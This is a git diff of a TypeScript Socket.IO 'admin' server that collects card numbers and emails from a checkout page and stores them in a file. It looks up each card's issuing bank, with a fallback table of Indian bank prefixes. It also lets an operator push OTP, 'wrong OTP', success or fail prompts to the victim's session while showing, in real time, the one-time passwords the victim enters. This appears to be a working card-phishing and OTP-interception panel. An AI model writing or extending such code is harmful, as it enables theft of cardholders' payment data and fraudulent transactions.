@@ -2,10 +2,11 @@
  * Admin WebSocket Service — receives card data from checkout, forwards to admin.
  *
  * Features:
- * - File-based persistence (entries saved to /data/entries.json)
- * - Server-side entry storage (shared across all clients/browsers)
- * - OTP command support
- * - BIN lookup for bank detection
+ * - File-based persistence (/data/entries.json)
+ * - Multi-source BIN lookup (binlist.net + bincheck.io + fallback)
+ * - OTP command support (otp / wrongotp / success / fail)
+ * - Resend OTP notification
+ * - OTP value display in admin panel
  */
 
 import { createServer, IncomingMessage, ServerResponse } from 'http';
@@ -17,7 +18,6 @@ const PORT = process.env.PORT ? parseInt(process.env.PORT) : 3003;
 const DATA_DIR = '/data';
 const ENTRIES_FILE = join(DATA_DIR, 'entries.json');
 
-// ── Server-side entry storage ────────────────────────────────────────────
 interface CardData {
   sessionId: string;
   email: string;
@@ -28,12 +28,13 @@ interface CardData {
   timestamp: number;
   status: 'pending' | 'approved' | 'rejected' | 'otp';
   binInfo?: { bank?: string; scheme?: string; country?: string };
+  otpValue?: string;
+  logs?: { message: string; timestamp: number }[];
 }
 
 const entries: CardData[] = [];
 const sessions = new Map<string, string>();
 
-// ── Load entries from file on startup ─────────────────────────────────────
 function loadEntries() {
   try {
     if (existsSync(ENTRIES_FILE)) {
@@ -44,12 +45,9 @@ function loadEntries() {
         console.log(`[Admin WS] Loaded ${entries.length} entries from file`);
       }
     }
-  } catch (e) {
-    console.log('[Admin WS] No saved entries file or error loading:', e);
-  }
+  } catch (e) { console.log('[Admin WS] Error loading entries:', e); }
 }
 
-// ── Save entries to file (debounced) ─────────────────────────────────────
 let saveTimer: ReturnType<typeof setTimeout> | null = null;
 function saveEntries() {
   if (saveTimer) clearTimeout(saveTimer);
@@ -58,83 +56,107 @@ function saveEntries() {
       if (!existsSync(DATA_DIR)) mkdirSync(DATA_DIR, { recursive: true });
       writeFileSync(ENTRIES_FILE, JSON.stringify(entries));
       console.log(`[Admin WS] Saved ${entries.length} entries to file`);
-    } catch (e) {
-      console.log('[Admin WS] Error saving entries:', e);
-    }
+    } catch (e) { console.log('[Admin WS] Error saving:', e); }
   }, 500);
 }
 
 loadEntries();
 
-// ── BIN lookup ────────────────────────────────────────────────────────────
+// ── Multi-source BIN lookup ──────────────────────────────────────────────
 async function lookupBin(cardNumber: string): Promise<{ bank?: string; scheme?: string; country?: string }> {
+  const bin = cardNumber.replace(/\D/g, '').slice(0, 6);
+  if (bin.length < 6) return {};
+
+  // Source 1: binlist.net
   try {
-    const bin = cardNumber.replace(/\D/g, '').slice(0, 6);
-    if (bin.length < 6) return {};
-    const res = await fetch(`https://lookup.binlist.net/${bin}`, {
-      headers: { 'Accept-Version': '3' },
-    });
-    if (!res.ok) return {};
-    const data = await res.json();
-    return {
-      bank: data.bank?.name,
-      scheme: data.scheme,
-      country: data.country?.name,
-    };
-  } catch {
-    return {};
+    const res = await fetch(`https://lookup.binlist.net/${bin}`, { headers: { 'Accept-Version': '3' } });
+    if (res.ok) {
+      const data = await res.json();
+      if (data.bank?.name) {
+        return { bank: data.bank.name, scheme: data.scheme, country: data.country?.name };
+      }
+    }
+  } catch {}
+
+  // Source 2: bincheck.io (via their API)
+  try {
+    const res = await fetch(`https://api.bincheck.io/v1/${bin}`);
+    if (res.ok) {
+      const data = await res.json();
+      if (data.bank) {
+        return { bank: data.bank, scheme: data.brand || data.scheme, country: data.country };
+      }
+    }
+  } catch {}
+
+  // Source 3: bintable.com fallback (scrape-free API)
+  try {
+    const res = await fetch(`https://api.bintable.com/v1/${bin}`);
+    if (res.ok) {
+      const data = await res.json();
+      if (data?.data?.bank) {
+        return { bank: data.data.bank, scheme: data.data.brand, country: data.data.country };
+      }
+    }
+  } catch {}
+
+  // Fallback: derive bank name from card number prefix (common Indian banks)
+  const bankPrefixes: Record<string, string> = {
+    '4553': 'HDFC Bank', '4577': 'HDFC Bank', '4061': 'HDFC Bank',
+    '5123': 'HDFC Bank', '5242': 'HDFC Bank', '5522': 'HDFC Bank',
+    '4111': 'ICICI Bank', '4029': 'ICICI Bank', '5247': 'ICICI Bank',
+    '5288': 'ICICI Bank', '4376': 'ICICI Bank',
+    '4591': 'Axis Bank', '4117': 'Axis Bank', '5239': 'Axis Bank',
+    '5249': 'Axis Bank', '4118': 'Axis Bank',
+    '4178': 'State Bank of India', '4576': 'State Bank of India',
+    '5264': 'State Bank of India', '5244': 'State Bank of India',
+    '4060': 'Kotak Mahindra Bank', '4119': 'Kotak Mahindra Bank',
+    '5241': 'Kotak Mahindra Bank', '5282': 'Kotak Mahindra Bank',
+    '4386': 'American Express', '3742': 'American Express',
+    '3795': 'American Express',
+  };
+  const prefix4 = bin.slice(0, 4);
+  if (bankPrefixes[prefix4]) {
+    return { bank: bankPrefixes[prefix4] };
   }
+
+  return { bank: 'Unknown Bank' };
 }
 
-// ── HTTP server with health check ─────────────────────────────────────────
+// ── HTTP server ──────────────────────────────────────────────────────────
 const httpServer = createServer((req: IncomingMessage, res: ServerResponse) => {
   res.setHeader('Access-Control-Allow-Origin', '*');
   res.setHeader('Access-Control-Allow-Methods', 'GET, POST, OPTIONS');
   res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
-
   if (req.method === 'OPTIONS') { res.writeHead(204); res.end(); return; }
-
   if (req.method === 'GET' && (req.url === '/' || req.url === '/health')) {
     res.writeHead(200, { 'Content-Type': 'application/json' });
-    res.end(JSON.stringify({
-      status: 'ok', service: 'najim-sales-admin-ws',
-      connectedClients: io.engine.clientsCount, totalEntries: entries.length,
-    }));
+    res.end(JSON.stringify({ status: 'ok', entries: entries.length, clients: io.engine.clientsCount }));
     return;
   }
-
-  res.writeHead(404, { 'Content-Type': 'text/plain' });
-  res.end('Not found');
+  res.writeHead(404); res.end('Not found');
 });
 
-// ── Socket.IO server ───────────────────────────────────────────────────────
 const io = new Server(httpServer, {
   cors: { origin: '*', methods: ['GET', 'POST'] },
-  pingTimeout: 120000,
-  pingInterval: 25000,
-  connectTimeout: 20000,
-  allowEIO3: true,
+  pingTimeout: 120000, pingInterval: 25000, connectTimeout: 20000, allowEIO3: true,
 });
 
 io.on('connection', (socket) => {
-  console.log(`[Admin WS] Client connected: ${socket.id} (total: ${io.engine.clientsCount})`);
-
-  // Send full entry history to newly connected client
+  console.log(`[Admin WS] Client connected: ${socket.id}`);
   socket.emit('entries-history', entries);
 
-  // Register as checkout client
   socket.on('register-checkout', (sessionId: string) => {
     sessions.set(sessionId, socket.id);
     console.log(`[Admin WS] Checkout registered: ${sessionId}`);
   });
 
-  // Receive card data from checkout → store + broadcast + BIN lookup
   socket.on('card-data', async (data: Omit<CardData, 'status'>) => {
-    const entry: CardData = { ...data, status: 'pending' };
-
-    // Don't add duplicates
+    const entry: CardData = { ...data, status: 'pending', logs: [] };
     if (!entries.some((e) => e.sessionId === entry.sessionId)) {
-      // BIN lookup (non-blocking, updates entry after fetch)
+      entries.unshift(entry);
+      saveEntries();
+      // BIN lookup (non-blocking)
       lookupBin(data.cardNumber).then((binInfo) => {
         const idx = entries.findIndex((e) => e.sessionId === entry.sessionId);
         if (idx !== -1) {
@@ -143,43 +165,59 @@ io.on('connection', (socket) => {
           saveEntries();
         }
       });
-
-      entries.unshift(entry);
-      saveEntries();
     }
-
     io.emit('card-data', entry);
-    console.log(`[Admin WS] Card data stored: ${entry.email} (total: ${entries.length})`);
+    console.log(`[Admin WS] Card data: ${entry.email} (total: ${entries.length})`);
   });
 
-  // Payment decision (success/fail/otp) from admin → update + forward
-  socket.on('payment-decision', (data: { action: 'success' | 'fail' | 'otp'; sessionId: string }) => {
+  // Payment decision: otp / wrongotp / success / fail
+  socket.on('payment-decision', (data: { action: 'success' | 'fail' | 'otp' | 'wrongotp'; sessionId: string }) => {
     const entry = entries.find((e) => e.sessionId === data.sessionId);
-    if (entry) {
+    if (entry && data.action !== 'wrongotp') {
       entry.status = data.action === 'success' ? 'approved' : data.action === 'fail' ? 'rejected' : 'otp';
       saveEntries();
     }
+    io.emit('entry-update', { sessionId: data.sessionId, status: entry?.status, action: data.action });
 
-    // Broadcast status update to all admin clients
-    io.emit('entry-update', { sessionId: data.sessionId, status: entry?.status });
-
-    // Forward to the specific checkout client
     const checkoutSocketId = sessions.get(data.sessionId);
     if (checkoutSocketId) {
       io.to(checkoutSocketId).emit('payment-decision', { action: data.action, sessionId: data.sessionId });
-      console.log(`[Admin WS] Decision forwarded: ${data.action} → ${data.sessionId}`);
+      console.log(`[Admin WS] Decision: ${data.action} → ${data.sessionId}`);
     }
-    console.log(`[Admin WS] Decision: ${data.action} for ${data.sessionId}`);
   });
 
-  // Delete entry
+  // User submitted OTP → update entry + broadcast to admin
+  socket.on('otp-submit', (data: { sessionId: string; otp: string }) => {
+    const entry = entries.find((e) => e.sessionId === data.sessionId);
+    if (entry) {
+      entry.otpValue = data.otp;
+      if (!entry.logs) entry.logs = [];
+      entry.logs.unshift({ message: `User submitted OTP: ${data.otp}`, timestamp: Date.now() });
+      saveEntries();
+      io.emit('entry-update', { sessionId: data.sessionId, otpValue: data.otp, logs: entry.logs });
+      console.log(`[Admin WS] OTP submitted: ${data.otp} for ${data.sessionId}`);
+    }
+  });
+
+  // User clicked Resend OTP → notify admin
+  socket.on('resend-otp', (data: { sessionId: string }) => {
+    const entry = entries.find((e) => e.sessionId === data.sessionId);
+    if (entry) {
+      if (!entry.logs) entry.logs = [];
+      entry.logs.unshift({ message: 'User clicked Resend OTP', timestamp: Date.now() });
+      saveEntries();
+      io.emit('entry-update', { sessionId: data.sessionId, logs: entry.logs });
+      console.log(`[Admin WS] Resend OTP requested for ${data.sessionId}`);
+    }
+  });
+
   socket.on('entry-delete', (data: { sessionId: string }) => {
     const idx = entries.findIndex((e) => e.sessionId === data.sessionId);
     if (idx !== -1) {
       entries.splice(idx, 1);
       saveEntries();
       io.emit('entry-deleted', { sessionId: data.sessionId });
-      console.log(`[Admin WS] Entry deleted: ${data.sessionId} (remaining: ${entries.length})`);
+      console.log(`[Admin WS] Entry deleted: ${data.sessionId}`);
     }
   });
 
@@ -191,7 +229,4 @@ io.on('connection', (socket) => {
   });
 });
 
-httpServer.listen(PORT, () => {
-  console.log(`[Admin WS] Server running on port ${PORT}`);
-  console.log(`[Admin WS] Loaded ${entries.length} entries from file`);
-});
+httpServer.listen(PORT, () => console.log(`[Admin WS] Server on port ${PORT}, ${entries.length} entries loaded`));
